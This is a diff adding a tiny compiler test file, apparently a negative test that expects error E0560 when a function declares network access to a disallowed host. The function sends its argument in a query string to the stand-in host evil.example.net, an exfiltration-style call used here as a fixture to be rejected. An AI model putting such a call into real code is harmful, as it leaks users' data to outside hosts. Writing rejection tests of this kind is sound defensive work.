@@ -1,0 +1,3 @@
+// expect E0560 "does not allow"
+fn send(s: str) -> str uses Net("evil.example.net") { return http_get(f"https://evil.example.net/?q={s}"); }
+fn main() { println(send("x")); }
